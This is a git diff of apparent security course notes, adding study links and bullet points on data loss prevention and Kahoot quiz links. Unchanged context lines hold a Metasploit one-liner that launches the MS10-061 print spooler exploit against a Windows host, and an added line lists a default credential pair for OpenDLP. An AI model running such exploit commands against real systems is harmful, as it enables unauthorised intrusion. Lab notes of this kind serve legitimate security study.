@@ -36,6 +36,20 @@ Windows 10 ova
 sudo lsof -i -P -n | grep LISTENooo]u7                        
 msfconsole -x "use exploit/windows/smb/ms10_061_spoolss; set PNAME XPSPrinter; set RHOST ; set LHOST ; set LPORT 4444; exploit; exit"
 
+
+# Data Loss Prevention
+* LAB 1: [World’s Biggest Data Breaches & Hacks — Information is Beautiful](https://informationisbeautiful.net/visualizations/worlds-biggest-data-breaches-hacks/)
+* Steganography: [Steganography Demo (vu.nl)](https://www.cs.vu.nl/~ast/books/mos2/zebras.html)
+* Regex Lab: [Learn Regex: A Beginner's Guide - SitePoint](https://www.sitepoint.com/learn-regex/)
+* Regex: [Test Mühendisliğine Giriş Eğitimi - Bölüm 1 (slideshare.net)](https://www.slideshare.net/MesutGne/test-mhendisliine-giri-eitimi-blm-1?next_slideshow=1)
+* Cert username: dlpuser/OpenDLP
+* Digital watermark
+* ReGex q
+* CISCO ESA - DLP
+* Microsoft 365 -> DLP is included -> could use Regulations to apply DLP rules
+
+Host Based DLP
+Network Based DLP
 # Kahoots
 - 1. Endpoint https://kahoot.it/challenge/?quiz-id=7e1ae79b-0fe7-4b3f-9006-c7f97e04b828&single-player=true
 - 2. Honeypot - https://kahoot.it/challenge/?quiz-id=1068ab51-9a3a-41de-b7c9-2c0add15d0d9&single-player=true
